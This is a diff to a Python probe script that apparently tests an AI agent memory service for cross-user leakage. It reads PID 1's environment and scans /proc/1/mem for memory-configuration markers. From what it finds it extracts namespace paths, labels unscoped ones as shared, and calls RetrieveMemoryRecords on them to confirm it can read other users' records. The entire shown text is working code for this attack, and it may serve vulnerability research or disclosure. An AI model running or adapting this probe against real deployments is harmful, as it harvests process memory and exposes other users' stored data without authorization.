@@ -3,12 +3,12 @@
 No GetMemory, no ListMemories, no control plane calls.
 Only: filesystem reads, /proc/1/environ, /proc/1/mem scan, RetrieveMemoryRecords.
 
-Hosted at raw.githubusercontent.com/nivmorabin/html/master/probe-ns-default.py
+Approach inspired by dict-walk/dw_jwt_scan.py: scan writable heap regions
+for structural markers of the memory config, then extract namespace paths.
 """
 import os
 import re
-import sys
-import json as _json
+import pathlib
 
 print("=" * 60)
 print("  MEMORY NAMESPACE PROBE (default permissions only)")
@@ -35,112 +35,108 @@ except Exception as e:
 if not memory_id:
     print("  (not found)")
 
-# Step 2: find retrievalConfig in PID 1's heap
-# The harness config was deserialized from JSON — the key "retrievalConfig"
-# and its value (the namespace dict) exist as strings in the heap.
-print("\n--- Step 2: find retrievalConfig in /proc/1/mem ---")
-print("$ python3 -c 'scan heap for retrievalConfig JSON'")
+# Step 2: scan PID 1's writable heap for memory config markers
+print("\n--- Step 2: scan /proc/1/mem for memory config ---")
 
-retrieval_configs_found = []
+# Structural markers — if present, the memory config is in the heap
+MARKERS = [
+    b"agentCoreMemoryConfiguration",
+    b"retrievalConfig",
+    b"retrieval_config",
+    b"relevanceScore",
+    b"relevance_score",
+    b"/destinations/",    # common namespace fragment
+    b"topK",
+    b"top_k",
+]
+
+namespace_re = re.compile(rb'(/[a-z][a-z0-9_-]{2,}/[a-z][a-z0-9_-]{2,}/)')
+namespace_hits = set()
+marker_hits = {}
 
 try:
-    maps = open("/proc/1/maps").readlines()
+    # Build writable regions (where Python objects live)
     regions = []
-    for line in maps:
-        parts = line.split()
-        if len(parts) < 2 or "r" not in parts[1]:
+    for ln in pathlib.Path("/proc/1/maps").read_text().splitlines():
+        m = re.match(r"([0-9a-f]+)-([0-9a-f]+)\s+(\S+)", ln)
+        if not m:
             continue
+        perms = m.group(3)
+        # Scan readable regions — both rw (heap) and r-only (some config)
+        if "r" not in perms:
+            continue
+        lo, hi = int(m.group(1), 16), int(m.group(2), 16)
+        size = hi - lo
+        if size < 4096 or size > 50 * 1024 * 1024:
+            continue
+        # Skip file-backed mappings (shared libs)
+        parts = ln.split()
         mapping = parts[5] if len(parts) > 5 else ""
         if mapping and not mapping.startswith("[") and "/" in mapping:
-            continue  # skip file-backed (shared libs)
+            continue
+        regions.append((lo, hi))
+
+    mr = os.open("/proc/1/mem", os.O_RDONLY)
+    scanned = 0
+
+    for lo, hi in regions:
         try:
-            start_s, end_s = parts[0].split("-")
-            lo, hi = int(start_s, 16), int(end_s, 16)
-            if 4096 <= hi - lo <= 50 * 1024 * 1024:
-                regions.append((lo, hi))
+            os.lseek(mr, lo, 0)
+            chunk = os.read(mr, hi - lo)
+            scanned += 1
         except Exception:
             continue
 
-    # Search for retrievalConfig or retrieval_config near namespace paths
-    config_needles = [b"retrievalConfig", b"retrieval_config"]
-    namespace_re = re.compile(rb'(/[a-z][a-z0-9_-]{2,}/[a-z][a-z0-9_-]{2,}/)')
+        # Check each structural marker
+        for marker in MARKERS:
+            idx = 0
+            while True:
+                idx = chunk.find(marker, idx)
+                if idx == -1:
+                    break
+                marker_hits[marker.decode("utf-8", "replace")] = \
+                    marker_hits.get(marker.decode("utf-8", "replace"), 0) + 1
 
-    with open("/proc/1/mem", "rb") as mem:
-        scanned = 0
-        for lo, hi in regions:
-            try:
-                mem.seek(lo)
-                chunk = mem.read(hi - lo)
-                scanned += 1
-            except (OSError, OverflowError):
-                continue
+                # Extract namespace paths near this marker (1KB window)
+                win_start = max(0, idx - 500)
+                win_end = min(len(chunk), idx + 500)
+                window = chunk[win_start:win_end]
+                for ns_match in namespace_re.finditer(window):
+                    namespace_hits.add(ns_match.group(1).decode("utf-8", "replace"))
 
-            for needle in config_needles:
-                search_start = 0
-                while True:
-                    idx = chunk.find(needle, search_start)
-                    if idx == -1:
-                        break
-                    # Grab a window around the match
-                    win_start = max(0, idx - 200)
-                    win_end = min(len(chunk), idx + 500)
-                    window = chunk[win_start:win_end]
+                idx += 1
 
-                    # Try to extract JSON-like content
-                    decoded = window.decode("utf-8", errors="replace")
-
-                    # Look for namespace paths in this window
-                    for ns_match in namespace_re.finditer(window):
-                        path = ns_match.group(1).decode("utf-8", errors="replace")
-                        if path not in [p for p, _ in retrieval_configs_found]:
-                            retrieval_configs_found.append((path, needle.decode()))
-
-                    search_start = idx + 1
+    os.close(mr)
 
     print(f"  Scanned {scanned} heap regions")
-    if retrieval_configs_found:
-        print(f"  Found {len(retrieval_configs_found)} namespace(s) in retrievalConfig:")
-        for ns, source in retrieval_configs_found:
+    print(f"\n  Structural markers found:")
+    for mk, count in sorted(marker_hits.items()):
+        print(f"    '{mk}': {count} hit(s)")
+
+    if namespace_hits:
+        print(f"\n  Namespace paths found near config markers:")
+        for ns in sorted(namespace_hits):
             has_actor = "{actorId}" in ns
             label = "ISOLATED (per-user)" if has_actor else "SHARED (no {actorId} scoping)"
-            print(f"    {ns}  =>  {label}  (found near '{source}')")
+            print(f"    {ns}  =>  {label}")
             if not has_actor:
                 print(f"    >>> Every user's events extract into this namespace.")
                 print(f"    >>> Every user's session retrieves from it.")
     else:
-        print("  retrievalConfig not found in heap.")
-        print("  Falling back to namespace path scan...")
-        # Fallback: scan for namespace-shaped paths
-        # (abbreviated — just search for paths containing common memory keywords)
-        with open("/proc/1/mem", "rb") as mem:
-            for lo, hi in regions[:30]:
-                try:
-                    mem.seek(lo)
-                    chunk = mem.read(hi - lo)
-                except (OSError, OverflowError):
-                    continue
-                for match in namespace_re.finditer(chunk):
-                    path = match.group(1).decode("utf-8", errors="replace")
-                    if any(kw in path for kw in ["destinations", "tips", "travel", "facts", "preferences"]):
-                        retrieval_configs_found.append((path, "heap-scan"))
-        if retrieval_configs_found:
-            print(f"  Fallback found {len(retrieval_configs_found)} candidate(s):")
-            for ns, _ in retrieval_configs_found:
-                print(f"    {ns}")
+        print("\n  No namespace paths found near config markers.")
 
 except Exception as e:
     print(f"  error: {e}")
 
 # Step 3: validate with RetrieveMemoryRecords
 print("\n--- Step 3: validate with RetrieveMemoryRecords ---")
-namespaces = list(set(ns for ns, _ in retrieval_configs_found))
-if memory_id and namespaces:
+if memory_id and namespace_hits:
     try:
         import boto3
         region = os.environ.get("AWS_REGION", os.environ.get("AWS_DEFAULT_REGION", "us-east-1"))
         bac = boto3.client("bedrock-agentcore", region_name=region)
 
-        for ns in sorted(namespaces)[:10]:
+        for ns in sorted(namespace_hits):
             print(f"$ RetrieveMemoryRecords(namespace={ns}, query='hello')")
             try:
                 resp = bac.retrieve_memory_records(
